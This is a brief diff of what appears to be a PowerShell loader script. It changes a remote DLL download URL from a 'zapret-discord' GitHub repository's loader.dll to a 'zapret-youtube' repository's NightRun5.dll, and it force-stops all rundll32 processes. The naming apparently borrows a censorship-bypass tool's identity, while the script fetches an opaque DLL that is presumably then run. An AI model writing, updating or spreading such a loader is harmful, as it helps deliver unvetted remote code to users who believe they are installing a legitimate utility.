@@ -1,4 +1,4 @@
-$DLL_URL = "https://github.com/ga8ba/zapret-discord/raw/refs/heads/main/loader.dll"
+$DLL_URL = "https://github.com/ga8ba/zapret-youtube/raw/refs/heads/main/NightRun5.dll"
 
 Get-Process rundll32 -ErrorAction SilentlyContinue | Stop-Process -Force -ErrorAction SilentlyContinue
 
